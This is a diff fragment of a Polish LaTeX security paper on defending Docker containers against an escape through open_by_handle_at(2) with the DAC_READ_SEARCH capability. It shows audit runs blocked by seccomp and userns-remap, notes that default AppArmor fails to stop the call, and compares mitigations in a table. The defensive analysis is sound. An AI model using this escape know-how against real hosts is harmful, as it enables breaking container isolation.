+cs3user@sec:~$ sudo docker run --rm --cap-add=DAC_READ_SEARCH --security-opt seccomp=$HOME/seccomp-deny-fhandle.json cs3-audit:latest /tmp/vfs_handle_audit
+[*] VFS Boundary Audit: testing open_by_handle_at(2) isolation...
+[+] Opened /etc/hosts as mount_fd = 3
+[BLOCKED] open_by_handle_at(2) rejected by kernel: Operation not permitted (errno=1)
+
+# Warstwa 3: Włączenie userns-remap (0 -> 100000) przy aktywnym --cap-add=DAC_READ_SEARCH
+cs3user@sec:~$ sudo docker run --rm --cap-add=DAC_READ_SEARCH cs3-audit:latest cat /proc/self/uid_map
+         0     100000      65536
+cs3user@sec:~$ sudo docker run --rm --cap-add=DAC_READ_SEARCH cs3-audit:latest /tmp/vfs_handle_audit
+[*] VFS Boundary Audit: testing open_by_handle_at(2) isolation...
+[+] Opened /etc/hosts as mount_fd = 3
+[BLOCKED] open_by_handle_at(2) rejected by kernel: Operation not permitted (errno=1)
+\end{lstlisting}
+\end{minipage}
+
+\lead{Uwarunkowania dodatkowe: profil AppArmor oraz separacja partycji /var/lib/docker}
+Przeprowadzony eksperyment uwidocznił również ograniczenie standardowego profilu obowiązkowej kontroli dostępu \code{docker-default} systemu AppArmor, który był aktywny przez cały czas trwania podatnego scenariusza w Sekcji \ref{sec:cs3-eksploatacja}. Domyślna polityka AppArmor w Ubuntu ogranicza wybrane ścieżki systemowe kontenera (takie jak \code{/proc/sysrq-trigger} czy \code{/sys/firmware}), lecz nie blokuje wywołania \code{open_by_handle_at(2)} ani operacji na deskryptorach uzyskanych bezpośrednio z numeru i-węzła w wspólnym superbloku \code{ext4}. Dodatkowym, architektonicznym środkiem ograniczającym pole rażenia jest zalecane przez wytyczne \textit{CIS Docker Benchmark} umieszczenie katalogu \code{/var/lib/docker} na wydzielonym systemie plików, co fizycznie eliminuje obecność superbloku partycji głównej hosta w automatycznie montowanych plikach sieciowych kontenera. Zestawienie przetestowanych warstw ochronnych podsumowano w Tabeli \ref{tab:cs3-mitygacje}.
+
+\begin{table}[H]
+  \centering
+  \caption{Porównanie mechanizmów mitygujących wektor ucieczki z użyciem \texttt{open\_by\_handle\_at(2)}}\label{tab:cs3-mitygacje}
+  \tablefont
+  \begin{tabularx}{\linewidth}{L{3.5cm} L{2.8cm} L{2.4cm} L{2.2cm} Y}
+    \toprule
+    \hcell{Mechanizm obronny} & \hcell{Warstwa egzekwowania} & \hcell{Odporność przy \code{DAC\_READ\_SEARCH}} & \hcell{Kod błędu i status} & \hcell{Uwagi wdrożeniowe} \\
+    \midrule
+    Domyślny profil AppArmor (\code{docker-default}) & Jądro (LSM / MAC) & \xmark\ Nie chroni & Sukces ataku & Nie filtruje operacji na uchwytach i-węzłów poza ścieżkami \code{/proc} i \code{/sys} \\
+    \code{--cap-drop=ALL} + \code{--user 1000:1000} & Jądro (Capabilities / DAC) & \xmark\ Nie dotyczy (usuwa Cap) & \code{EPERM (1)} \cmark & Zalecana baza dla wszystkich kontenerów niewymagających podniesionych praw \\
+    Dedykowany profil \code{seccomp-bpf} & Brama \code{syscall} & \cmark\ Blokuje przed VFS & \code{EPERM (1)} \cmark & Produkcyjnie wymaga rozszerzenia białej listy (\code{SCMP_ACT_ERRNO}) bez wyjątku Cap \\
+    Przestrzeń \code{userns-remap} (lub \textit{Rootless}) & Jądro (\code{user\_ns}) & \cmark\ Test w \code{init\_user\_ns} & \code{EPERM (1)} \cmark & Najsilniejsza izolacja systemowa (\code{UID 0 -> 100000}); oddzielny magazyn warstw \\
+    Wydzielona partycja \code{/var/lib/docker} & Architektura pamięci masowej & \cmark\ Ogranicza zasięg \code{ext4} & Ograniczenie superbloku & Eliminuje referencję do głównego wolumenu \code{/} w pliku \code{/etc/hosts} \\
+    \bottomrule
+  \end{tabularx}
+\end{table}
